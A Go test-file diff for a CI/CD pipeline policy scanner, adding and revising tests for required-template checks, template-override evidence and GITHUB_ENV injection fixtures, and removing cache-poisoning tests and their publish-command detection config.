+		thin := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{
+				{
+					Kind:           "component",
+					Source:         "gitlab.example.com/components/sast/sast@1.0.0",
+					Path:           "components/sast/sast",
+					OverriddenJobs: []ir.OverriddenJob{{Name: "build"}},
+				},
+			},
+		}
+		thinFindings, err := evaluateStrict(engine, context.Background(), thin, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		hits := 0
+		for _, f := range thinFindings {
+			if f.Code != "ISSUE-409" {
+				continue
+			}
+			hits++
+			if got, ok := f.Data["overrideFingerprint"].(string); !ok || got != "" {
+				t.Errorf("ISSUE-409: overrideFingerprint = %v, want an empty string", f.Data["overrideFingerprint"])
+			}
+			gotJobs, err := json.Marshal(f.Data["overriddenJobs"])
+			if err != nil {
+				t.Fatalf("marshal overriddenJobs: %v", err)
+			}
+			if string(gotJobs) != `[{"keys":[],"name":"build"}]` {
+				t.Errorf("ISSUE-409: overriddenJobs = %s, want the job with an empty key list", gotJobs)
+			}
+		}
+		if hits != 1 {
+			t.Fatalf("expected 1 ISSUE-409 finding on an include without override evidence, got %d", hits)
+		}
+	})
 }
 
-// TestIssue405_TemplateMissing flags DNF groups whose required
-// templates are missing. Template includes (project/remote/local/
-// template) are considered; components and hardcoded origins are
-// ignored.
+// TestIssue405_TemplateMissing pins row 107 (platform QUESTIONS, 2026-09-18):
+// a pipeline that satisfies no required-template alternative produces ONE
+// finding for the rule, carrying every missing template as data, one list per
+// alternative in config order. Template includes (project/remote/local/
+// template) are considered; components and hardcoded origins are ignored.
 func TestIssue405_TemplateMissing(t *testing.T) {
 	engine := opaengine.New()
 	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
@@ -3086,36 +4792,137 @@ func TestIssue405_TemplateMissing(t *testing.T) {
 		"pipelineMustIncludeTemplate": map[string]any{
 			"requiredGroups": []any{
 				[]any{"templates/go/go", "templates/trivy/trivy"},
+				[]any{"templates/full-security/full-security"},
 			},
 		},
 	}
-	pipeline := &ir.NormalizedPipeline{
-		Provider: ir.ProviderGitLab,
-		Includes: []ir.Include{
-			{Kind: "project", Source: "group/templates/templates/go/go.yml", Path: "group/templates/templates/go/go.yml", AltPath: "templates/go/go"},
-			// a component should NOT satisfy a template requirement
-			{Kind: "component", Source: "gitlab.example.com/components/trivy/trivy@1.0.0", Path: "components/trivy/trivy"},
-		},
-	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
-	if err != nil {
-		t.Fatalf("evaluate: %v", err)
-	}
-	hits := map[string]bool{}
-	for _, f := range findings {
-		if f.Code == "ISSUE-405" {
-			path, _ := f.Data["templatePath"].(string)
-			hits[path] = true
+
+	t.Run("no group satisfied names every missing template once", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{
+				// a component must NOT satisfy a template requirement
+				{Kind: "component", Source: "gitlab.example.com/components/trivy/trivy@1.0.0", Path: "components/trivy/trivy"},
+			},
 		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		assertOneMissingGroupsFinding(t, findings, "ISSUE-405",
+			"The pipeline includes none of the required templates.",
+			[][]string{
+				{"templates/go/go", "templates/trivy/trivy"},
+				{"templates/full-security/full-security"},
+			},
+			"templatePath")
+	})
+
+	t.Run("a half-satisfied group reports only what it still misses", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{
+				{Kind: "project", Source: "group/templates/templates/go/go.yml", Path: "group/templates/templates/go/go.yml", AltPath: "templates/go/go"},
+				{Kind: "component", Source: "gitlab.example.com/components/trivy/trivy@1.0.0", Path: "components/trivy/trivy"},
+			},
+		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		assertOneMissingGroupsFinding(t, findings, "ISSUE-405",
+			"The pipeline includes none of the required templates.",
+			[][]string{
+				{"templates/trivy/trivy"},
+				{"templates/full-security/full-security"},
+			},
+			"templatePath")
+	})
+
+	t.Run("a satisfied group silences the rule", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{
+				{Kind: "project", Source: "group/templates/full-security.yml", Path: "group/templates/full-security.yml", AltPath: "templates/full-security/full-security"},
+			},
+		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		for _, f := range findings {
+			if f.Code == "ISSUE-405" {
+				t.Errorf("second group satisfied; the rule must stay silent, got %+v", f)
+			}
+		}
+	})
+}
+
+// TestIssue405_TemplateMissing_MatchesByTemplateIdentity covers the
+// repository layout where the template's file path in its source project has
+// nothing to do with the name its version tags are pinned under:
+// `project: bigtech-150/templates/hub, ref: gitleaks@1.2.2, file: /jobs/gitleaks/gitleaks.yml`.
+// GitLab serves the include's location as `jobs/gitleaks/gitleaks.yml`, so
+// neither Path nor its extension-less AltPath ever equals the required
+// template name "gitleaks" - only the include's own TemplatePath (the
+// identity the collector reads off the ref) does.
+func TestIssue405_TemplateMissing_MatchesByTemplateIdentity(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
 	}
-	if !hits["templates/trivy/trivy"] {
-		t.Fatalf("expected trivy template flagged, got %v", hits)
+	include := ir.Include{
+		Kind:         "project",
+		Source:       "jobs/gitleaks/gitleaks.yml",
+		Path:         "jobs/gitleaks/gitleaks.yml",
+		AltPath:      "jobs/gitleaks/gitleaks",
+		TemplatePath: "gitleaks",
 	}
-	if hits["templates/go/go"] {
-		t.Fatalf("unexpected flag on present template: %v", hits)
-	}
-	assertSubjectKey(t, findings, "ISSUE-405", "templatePath", []string{"templates/trivy/trivy"})
-	assertNoJob(t, findings, "ISSUE-405")
+
+	t.Run("the required template's own identity satisfies the group", func(t *testing.T) {
+		cfg := map[string]any{
+			"pipelineMustIncludeTemplate": map[string]any{
+				"requiredGroups": []any{
+					[]any{"gitleaks"},
+				},
+			},
+		}
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{include},
+		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		for _, f := range findings {
+			if f.Code == "ISSUE-405" {
+				t.Errorf("the template's own identity satisfies the group; the rule must stay silent, got %+v", f)
+			}
+		}
+	})
+
+	t.Run("a different required template still reports missing", func(t *testing.T) {
+		cfg := map[string]any{
+			"pipelineMustIncludeTemplate": map[string]any{
+				"requiredGroups": []any{
+					[]any{"other"},
+				},
+			},
+		}
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{include},
+		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		assertOneMissingGroupsFinding(t, findings, "ISSUE-405",
+			"The pipeline includes none of the required templates.",
+			[][]string{{"other"}},
+			"templatePath")
+	})
 }
 
 // TestIssue406_TemplateOverridden flags required templates whose
@@ -3132,21 +4939,28 @@ func TestIssue406_TemplateOverridden(t *testing.T) {
 			},
 		},
 	}
+	// Values is the whole local job block, matched keys and unmatched ones
+	// alike; the finding carries the names and the keys, never the content.
+	overridden := []ir.OverriddenJob{
+		{Name: "build", Keys: []string{"script"}, Values: map[string]any{
+			"script":    []any{"make"},
+			"variables": map[string]any{"BUILD_CMD": "make release"},
+		}},
+	}
 	pipeline := &ir.NormalizedPipeline{
 		Provider: ir.ProviderGitLab,
 		Includes: []ir.Include{
 			{
-				Kind:    "project",
-				Source:  "group/templates/templates/go/go.yml",
-				Path:    "group/templates/templates/go/go.yml",
-				AltPath: "templates/go/go",
-				OverriddenJobs: []ir.OverriddenJob{
-					{Name: "build", Keys: []string{"script"}},
-				},
+				Kind:                "project",
+				Source:              "group/templates/templates/go/go.yml",
+				Path:                "group/templates/templates/go/go.yml",
+				AltPath:             "templates/go/go",
+				OverriddenJobs:      overridden,
+				OverrideFingerprint: ir.OverrideFingerprint(overridden),
 			},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -3161,29 +4975,93 @@ func TestIssue406_TemplateOverridden(t *testing.T) {
 	}
 	assertSubjectKey(t, findings, "ISSUE-406", "templatePath", []string{"templates/go/go"})
 	assertNoJob(t, findings, "ISSUE-406")
-}
+	assertOverrideEvidence(t, findings, "ISSUE-406", ir.OverrideFingerprint(overridden),
+		`[{"keys":["script"],"name":"build"}]`, "make")
 
-// parseGitHubStepsUses extracts `steps[].uses` entries from a workflow
-// job. Only `uses` is needed for the currently ported policies; the
-// accompanying `with:` block is left empty since no rule reads it yet.
-func parseGitHubStepsUses(v any) []ir.Action {
-	list, ok := v.([]any)
-	if !ok {
-		return nil
-	}
-	out := make([]ir.Action, 0, len(list))
-	for _, item := range list {
-		step, ok := toStringMap(item)
-		if !ok {
-			continue
+	// Row 85 (platform QUESTIONS, 2026-09-16): the override evidence is
+	// evidence, not a precondition. An include whose fingerprint or key list
+	// the collector could not produce is still an overridden template, so the
+	// finding must come out with a thinner payload rather than disappear.
+	t.Run("evidence missing still denies", func(t *testing.T) {
+		thin := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{
+				{
+					Kind:           "project",
+					Source:         "group/templates/templates/go/go.yml",
+					Path:           "group/templates/templates/go/go.yml",
+					AltPath:        "templates/go/go",
+					OverriddenJobs: []ir.OverriddenJob{{Name: "build"}},
+				},
+			},
 		}
-		uses, ok := step["uses"].(string)
-		if !ok || uses == "" {
-			continue
+		thinFindings, err := evaluateStrict(engine, context.Background(), thin, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
 		}
-		out = append(out, ir.Action{Uses: uses})
-	}
-	return out
+		hits := 0
+		for _, f := range thinFindings {
+			if f.Code != "ISSUE-406" {
+				continue
+			}
+			hits++
+			if got, ok := f.Data["overrideFingerprint"].(string); !ok || got != "" {
+				t.Errorf("ISSUE-406: overrideFingerprint = %v, want an empty string", f.Data["overrideFingerprint"])
+			}
+			gotJobs, err := json.Marshal(f.Data["overriddenJobs"])
+			if err != nil {
+				t.Fatalf("marshal overriddenJobs: %v", err)
+			}
+			if string(gotJobs) != `[{"keys":[],"name":"build"}]` {
+				t.Errorf("ISSUE-406: overriddenJobs = %s, want the job with an empty key list", gotJobs)
+			}
+		}
+		if hits != 1 {
+			t.Fatalf("expected 1 ISSUE-406 finding on an include without override evidence, got %d", hits)
+		}
+	})
+
+	// Same repository layout as TestIssue405_TemplateMissing_MatchesByTemplateIdentity:
+	// the required template's file path has nothing to do with the name its
+	// tags are pinned under, so only TemplatePath (the include's own
+	// identity) can match the required name.
+	t.Run("matches by template identity when the file path does not", func(t *testing.T) {
+		idCfg := map[string]any{
+			"pipelineMustIncludeTemplate": map[string]any{
+				"requiredGroups": []any{
+					[]any{"gitleaks"},
+				},
+			},
+		}
+		idOverridden := []ir.OverriddenJob{{Name: "scan", Keys: []string{"image"}}}
+		idPipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{
+				{
+					Kind:                "project",
+					Source:              "jobs/gitleaks/gitleaks.yml",
+					Path:                "jobs/gitleaks/gitleaks.yml",
+					AltPath:             "jobs/gitleaks/gitleaks",
+					TemplatePath:        "gitleaks",
+					OverriddenJobs:      idOverridden,
+					OverrideFingerprint: ir.OverrideFingerprint(idOverridden),
+				},
+			},
+		}
+		idFindings, err := evaluateStrict(engine, context.Background(), idPipeline, idCfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		hits := 0
+		for _, f := range idFindings {
+			if f.Code == "ISSUE-406" {
+				hits++
+			}
+		}
+		if hits != 1 {
+			t.Fatalf("expected 1 ISSUE-406 finding matched by template identity, got %d", hits)
+		}
+	})
 }
 
 // TestIssue302_SecretsInherit flags reusable-workflow calls that
@@ -3222,7 +5100,7 @@ func TestIssue302_SecretsInherit(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -3281,7 +5159,7 @@ func TestIssue309_OverprovisionedSecrets(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -3333,17 +5211,26 @@ func TestIssue209_GitHubEnvInjection(t *testing.T) {
 		// orders: base64 after the var, and base64 before it.
 		{"violation_base64_elsewhere.yml", []string{"violation_base64_elsewhere/bad"}},
 		{"violation_base64_before.yml", []string{"violation_base64_before/bad"}},
+		// || expands to an operand: the body itself lands in $GITHUB_ENV (#624).
+		{"violation_boolean_operand_to_env.yml", []string{"violation_boolean_operand_to_env/bad"}},
+		{"violation_boolean_operand_env_bound.yml", []string{"violation_boolean_operand_env_bound/heredoc", "violation_boolean_operand_env_bound/redirect"}},
+		// An index holding a literal reads the field it names.
+		{"violation_index_to_env.yml", []string{"violation_index_to_env/bad"}},
+		// A number as an index keeps the field after it.
+		{"violation_index_number_to_env.yml", []string{"violation_index_number_to_env/bad"}},
 		// Clean — each MUST stay silent (true-negative / false-positive guards).
-		{"clean_env_binding.yml", nil},          // env-bound title (single-line) to $GITHUB_ENV
-		{"clean_env_bound_ref_to_env.yml", nil}, // env-bound ref (single-line) to $GITHUB_ENV
-		{"clean_env_base64.yml", nil},           // env-bound body, but base64-encoded
-		{"clean_literal.yml", nil},              // static value
-		{"clean_pr_number.yml", nil},            // numeric field, not injectable
-		{"clean_head_sha.yml", nil},             // SHA, not injectable
-		{"clean_action_enum.yml", nil},          // enum, not injectable
-		{"clean_base_default_branch.yml", nil},  // base repo metadata (#230), not the fork's
-		{"clean_tojson.yml", nil},               // toJSON escapes the newline
-		{"clean_cross_line.yml", nil},           // sink and expression on different lines
+		{"clean_env_binding.yml", nil},             // env-bound title (single-line) to $GITHUB_ENV
+		{"clean_env_bound_ref_to_env.yml", nil},    // env-bound ref (single-line) to $GITHUB_ENV
+		{"clean_env_base64.yml", nil},              // env-bound body, but base64-encoded
+		{"clean_literal.yml", nil},                 // static value
+		{"clean_pr_number.yml", nil},               // numeric field, not injectable
+		{"clean_head_sha.yml", nil},                // SHA, not injectable
+		{"clean_action_enum.yml", nil},             // enum, not injectable
+		{"clean_base_default_branch.yml", nil},     // base repo metadata (#230), not the fork's
+		{"clean_tojson.yml", nil},                  // toJSON escapes the newline
+		{"clean_cross_line.yml", nil},              // sink and expression on different lines
+		{"clean_boolean_to_env.yml", nil},          // comparison / contains() is true or false (#624)
+		{"clean_and_left_operand_to_env.yml", nil}, // the left operand of && only comes out empty (#624)
 	}
 
 	engine := opaengine.New()
@@ -3369,7 +5256,7 @@ func TestIssue209_GitHubEnvInjection(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -3472,7 +5359,7 @@ func TestIssue105_ContainerHardcodedCredentials(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -3528,7 +5415,7 @@ func TestIssue104_ActionUnpinned(t *testing.T) {
 				t.Fatalf("read fixture: %v", err)
 			}
 			pipeline := parseGitHubActions(t, data)
-			findings, err := engine.Evaluate(context.Background(), pipeline, tc.cfg)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, tc.cfg)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -3581,7 +5468,7 @@ func TestIssue210_BotConditions(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -3638,7 +5525,7 @@ func TestIssue303_UnredactedSecrets(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -3659,272 +5546,6 @@ func TestIssue303_UnredactedSecrets(t *testing.T) {
 	}
 }
 
-// TestIssue705_CachePoisoning flags release/publish workflows that
-// restore a build cache without a release-ref-scoped key. A plain CI
-// workflow or a release workflow with the ref woven into the cache
-// key stays silent.
-func TestIssue705_CachePoisoning(t *testing.T) {
-	cases := []struct {
-		fixture      string
-		expectedHits []string
-	}{
-		{"violation_release_unkeyed.yml", []string{"violation_release_unkeyed/publish"}},
-		{"violation_publish_action.yml", []string{"violation_publish_action/build"}},
-		{"clean_release_scoped_key.yml", nil},
-		{"clean_cache_disabled.yml", nil},
-		{"clean_ci_no_publish.yml", nil},
-		// PR #300 review: FP — no restorable cache must stay silent.
-		{"clean_setup_node_nocache.yml", nil},
-		{"clean_gradle_cache_disabled.yml", nil},
-		{"clean_setup_go_false_caps.yml", nil},
-		// PR #300 review: FN — unscoped restore-keys fallback.
-		{"violation_restore_keys.yml", []string{"violation_restore_keys/publish"}},
-		// PR #300 review: FN — publish script (push+tags) is release intent.
-		{"violation_pushtags_publish_script.yml", []string{"violation_pushtags_publish_script/publish"}},
-		// PR #300 review: FN — Swatinem/rust-cache + cargo publish.
-		{"violation_rust_cache.yml", []string{"violation_rust_cache/publish"}},
-		// PR #300 review: FN — inert cache: false on always-restore actions/cache.
-		{"violation_inert_cache_false.yml", []string{"violation_inert_cache_false/publish"}},
-		// PR #300 bot review: publishScriptExcludePatterns vetoes `npm publish --dry-run`.
-		{"clean_publish_dry_run.yml", nil},
-		// PR #300 bot review: enableContains — build-push-action GHA cache flags, registry cache does not.
-		{"violation_buildpush_gha_cache.yml", []string{"violation_buildpush_gha_cache/publish"}},
-		{"clean_buildpush_registry_cache.yml", nil},
-	}
-
-	engine := opaengine.New()
-	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
-		t.Fatalf("load embedded policies: %v", err)
-	}
-	for _, tc := range cases {
-		t.Run(tc.fixture, func(t *testing.T) {
-			tmp := t.TempDir()
-			wfDir := filepath.Join(tmp, ".github", "workflows")
-			if err := os.MkdirAll(wfDir, 0o755); err != nil {
-				t.Fatal(err)
-			}
-			src := filepath.Join("testdata", "ISSUE-705", "github", tc.fixture)
-			data, err := os.ReadFile(src)
-			if err != nil {
-				t.Fatalf("read fixture: %v", err)
-			}
-			if err := os.WriteFile(filepath.Join(wfDir, tc.fixture), data, 0o644); err != nil {
-				t.Fatal(err)
-			}
-			pipeline, _, err := githubpkg.ScanGitHubWorkflowsWithProgress("owner/repo", "main", tmp, "", false, true, nil)
-			if err != nil {
-				t.Fatalf("scan: %v", err)
-			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, issue705DefaultConfig())
-			if err != nil {
-				t.Fatalf("evaluate: %v", err)
-			}
-			hits := make([]string, 0)
-			for _, f := range findings {
-				if f.Code != "ISSUE-705" {
-					continue
-				}
-				hits = append(hits, f.Job)
-			}
-			sort.Strings(hits)
-			expected := append([]string(nil), tc.expectedHits...)
-			sort.Strings(expected)
-			if !stringSlicesEqual(hits, expected) {
-				t.Fatalf("%s: expected %v, got %v", tc.fixture, expected, hits)
-			}
-		})
-	}
-}
-
-// issue705DefaultConfig mirrors the shipped .plumber.yaml lists for the
-// cache-poisoning control. The action/script inventories are config, not
-// hardcoded, so the rego reads them from input.config.cachePoisoning.
-func issue705DefaultConfig() map[string]any {
-	return map[string]any{
-		"cachePoisoning": map[string]any{
-			"publishActions": []string{
-				"pypa/gh-action-pypi-publish",
-				"JS-DevTools/npm-publish",
-				"gradle/publish-plugin",
-				"softprops/action-gh-release",
-				"ncipollo/release-action",
-				"goreleaser/goreleaser-action",
-				"crazy-max/ghaction-docker-buildx",
-				"changesets/action",
-			},
-			"cacheActions": []map[string]any{
-				{"action": "actions/cache", "mode": "always"},
-				{"action": "actions/cache/restore", "mode": "always"},
-				{"action": "Swatinem/rust-cache", "mode": "always"},
-				{"action": "actions/setup-go", "mode": "default", "disableInput": "cache", "disableValue": false},
-				{"action": "gradle/actions/setup-gradle", "mode": "default", "disableInput": "cache-disabled", "disableValue": true},
-				{"action": "actions/setup-node", "mode": "opt-in", "enableInput": "cache"},
-				{"action": "actions/setup-python", "mode": "opt-in", "enableInput": "cache"},
-				{"action": "actions/setup-java", "mode": "opt-in", "enableInput": "cache"},
-				{"action": "pnpm/action-setup", "mode": "opt-in", "enableInput": "cache"},
-				{"action": "docker/build-push-action", "mode": "opt-in", "enableInput": "cache-from", "enableContains": "type=gha"},
-			},
-			"publishScriptPatterns": []string{
-				`(?i)(npm|pnpm|yarn|bun)\s+publish`,
-				`(?i)cargo\s+publish`,
-				`(?i)twine\s+upload`,
-				`(?i)poetry\s+publish`,
-				`(?i)gh\s+release\s+create`,
-				`(?i)goreleaser\s+release`,
-				`(?i)semantic-release`,
-				`(?i)gradlew?\b[^\n]*\bpublish`,
-				`(?i)\bmvnw?\b[^\n]*\bdeploy\b`,
-				`(?i)dotnet\s+nuget\s+push`,
-				`(?i)gem\s+push`,
-				`(?i)docker\s+push`,
-			},
-			"publishScriptExcludePatterns": []string{
-				`(?i)--dry-run`,
-				`(?i)publishToMavenLocal`,
-			},
-		},
-	}
-}
-
-// TestIssue705_CachePoisoning_ExcludeVeto proves publishScriptExcludePatterns
-// is what silences a `--dry-run` verification job: without the exclude the
-// same job flags, with it the job is clean. Guards the _script_excluded veto.
-func TestIssue705_CachePoisoning_ExcludeVeto(t *testing.T) {
-	engine := opaengine.New()
-	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
-		t.Fatalf("load embedded policies: %v", err)
-	}
-	tmp := t.TempDir()
-	wfDir := filepath.Join(tmp, ".github", "workflows")
-	if err := os.MkdirAll(wfDir, 0o755); err != nil {
-		t.Fatal(err)
-	}
-	data, err := os.ReadFile(filepath.Join("testdata", "ISSUE-705", "github", "clean_publish_dry_run.yml"))
-	if err != nil {
-		t.Fatalf("read fixture: %v", err)
-	}
-	if err := os.WriteFile(filepath.Join(wfDir, "clean_publish_dry_run.yml"), data, 0o644); err != nil {
-		t.Fatal(err)
-	}
-	pipeline, _, err := githubpkg.ScanGitHubWorkflowsWithProgress("owner/repo", "main", tmp, "", false, true, nil)
-	if err != nil {
-		t.Fatalf("scan: %v", err)
-	}
-	count := func(t *testing.T, cfg map[string]any) int {
-		t.Helper()
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
-		if err != nil {
-			t.Fatalf("evaluate: %v", err)
-		}
-		n := 0
-		for _, f := range findings {
-			if f.Code == "ISSUE-705" {
-				n++
-			}
-		}
-		return n
-	}
-	cache := []map[string]any{{"action": "actions/cache", "mode": "always"}}
-
-	t.Run("without exclude the dry-run job flags", func(t *testing.T) {
-		cfg := map[string]any{"cachePoisoning": map[string]any{
-			"publishScriptPatterns": []string{`(?i)npm\s+publish`},
-			"cacheActions":          cache,
-		}}
-		if n := count(t, cfg); n != 1 {
-			t.Fatalf("expected 1 finding without exclude, got %d", n)
-		}
-	})
-
-	t.Run("with --dry-run exclude the job is silent", func(t *testing.T) {
-		cfg := map[string]any{"cachePoisoning": map[string]any{
-			"publishScriptPatterns":        []string{`(?i)npm\s+publish`},
-			"publishScriptExcludePatterns": []string{`(?i)--dry-run`},
-			"cacheActions":                 cache,
-		}}
-		if n := count(t, cfg); n != 0 {
-			t.Fatalf("expected 0 findings with exclude, got %d", n)
-		}
-	})
-}
-
-// TestIssue705_CachePoisoning_Configurable proves the action inventory is
-// config-driven: an org-specific publish action flags only when the org
-// declares it in publishActions, not because it is hardcoded.
-func TestIssue705_CachePoisoning_Configurable(t *testing.T) {
-	engine := opaengine.New()
-	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
-		t.Fatalf("load embedded policies: %v", err)
-	}
-	scan := func(t *testing.T) *ir.NormalizedPipeline {
-		t.Helper()
-		tmp := t.TempDir()
-		wfDir := filepath.Join(tmp, ".github", "workflows")
-		if err := os.MkdirAll(wfDir, 0o755); err != nil {
-			t.Fatal(err)
-		}
-		data, err := os.ReadFile(filepath.Join("testdata", "ISSUE-705", "github", "violation_custom_publish_action.yml"))
-		if err != nil {
-			t.Fatalf("read fixture: %v", err)
-		}
-		if err := os.WriteFile(filepath.Join(wfDir, "violation_custom_publish_action.yml"), data, 0o644); err != nil {
-			t.Fatal(err)
-		}
-		pipeline, _, err := githubpkg.ScanGitHubWorkflowsWithProgress("owner/repo", "main", tmp, "", false, true, nil)
-		if err != nil {
-			t.Fatalf("scan: %v", err)
-		}
-		return pipeline
-	}
-	countHits := func(t *testing.T, cfg map[string]any) int {
-		t.Helper()
-		findings, err := engine.Evaluate(context.Background(), scan(t), cfg)
-		if err != nil {
-			t.Fatalf("evaluate: %v", err)
-		}
-		n := 0
-		for _, f := range findings {
-			if f.Code == "ISSUE-705" {
-				n++
-			}
-		}
-		return n
-	}
-
-	cacheAlways := []map[string]any{{"action": "actions/cache", "mode": "always"}}
-
-	t.Run("custom publish action not configured stays silent", func(t *testing.T) {
-		cfg := map[string]any{"cachePoisoning": map[string]any{
-			"publishActions": []string{"pypa/gh-action-pypi-publish"},
-			"cacheActions":   cacheAlways,
-		}}
-		if n := countHits(t, cfg); n != 0 {
-			t.Fatalf("expected 0 findings, got %d", n)
-		}
-	})
-
-	t.Run("custom publish action configured flags", func(t *testing.T) {
-		cfg := map[string]any{"cachePoisoning": map[string]any{
-			"publishActions": []string{"my-org/ship-it"},
-			"cacheActions":   cacheAlways,
-		}}
-		if n := countHits(t, cfg); n != 1 {
-			t.Fatalf("expected 1 finding, got %d", n)
-		}
-	})
-
-	t.Run("allowedJobs glob suppresses a flagged job", func(t *testing.T) {
-		cfg := map[string]any{"cachePoisoning": map[string]any{
-			"publishActions": []string{"my-org/ship-it"},
-			"cacheActions":   cacheAlways,
-			"allowedJobs":    []string{"*/release"},
-		}}
-		if n := countHits(t, cfg); n != 0 {
-			t.Fatalf("expected 0 findings (job allowlisted), got %d", n)
-		}
-	})
-}
-
 // TestIssue601_SecurityPolicyProject flags a GitLab project that does not link
 // the expected security policy project. Singleton. Abstains when the linkage
 // could not be read (known=false) or was not collected.
@@ -3933,18 +5554,32 @@ func TestIssue601_SecurityPolicyProject(t *testing.T) {
 	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
 		t.Fatalf("load embedded policies: %v", err)
 	}
-	count601 := func(p *ir.NormalizedPipeline, cfg map[string]any) int {
-		findings, err := engine.Evaluate(context.Background(), p, cfg)
+	only601 := func(p *ir.NormalizedPipeline, cfg map[string]any) []opaengine.Finding {
+		t.Helper()
+		findings, err := evaluateStrict(engine, context.Background(), p, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
-		n := 0
+		var out []opaengine.Finding
 		for _, f := range findings {
 			if f.Code == "ISSUE-601" {
-				n++
+				out = append(out, f)
 			}
 		}
-		return n
+		return out
+	}
+	count601 := func(p *ir.NormalizedPipeline, cfg map[string]any) int {
+		return len(only601(p, cfg))
+	}
+	// oneMessage601 is for the mismatch cases, whose _linked_subject branch is
+	// only observable in the rendered sentence (PR #484 review, test coverage).
+	oneMessage601 := func(p *ir.NormalizedPipeline, cfg map[string]any) string {
+		t.Helper()
+		found := only601(p, cfg)
+		if len(found) != 1 {
+			t.Fatalf("expected exactly 1 ISSUE-601 finding, got %d", len(found))
+		}
+		return found[0].Message
 	}
 	gl := func(sp *ir.SecurityPolicyProjectState) *ir.NormalizedPipeline {
 		return &ir.NormalizedPipeline{Provider: ir.ProviderGitLab, SecurityPolicyProject: sp}
@@ -3960,12 +5595,21 @@ func TestIssue601_SecurityPolicyProject(t *testing.T) {
 		t.Fatalf("require-any, a project linked: expected 0 ISSUE-601, got %d", got)
 	}
 
-	// Expected id: wrong linked -> fires; matching -> passes.
-	if got := count601(gl(&ir.SecurityPolicyProjectState{Known: true, LinkedProjectID: 5}), expect9); got != 1 {
-		t.Fatalf("expected id 9, linked 5: expected 1 ISSUE-601, got %d", got)
+	// Expected id: wrong linked -> fires; matching -> passes. The linkage here
+	// carries no path, so the sentence names the id alone: the path-present
+	// branch of _linked_subject would render an empty pair of backquotes.
+	if got := oneMessage601(gl(&ir.SecurityPolicyProjectState{Known: true, LinkedProjectID: 5}), expect9); !strings.Contains(got, "(id `5`) is not the expected one (expected id `9`)") {
+		t.Errorf("an id-only linkage must name the id alone, with no empty path token: %q", got)
 	}
 	if got := count601(gl(&ir.SecurityPolicyProjectState{Known: true, LinkedProjectID: 9}), expect9); got != 0 {
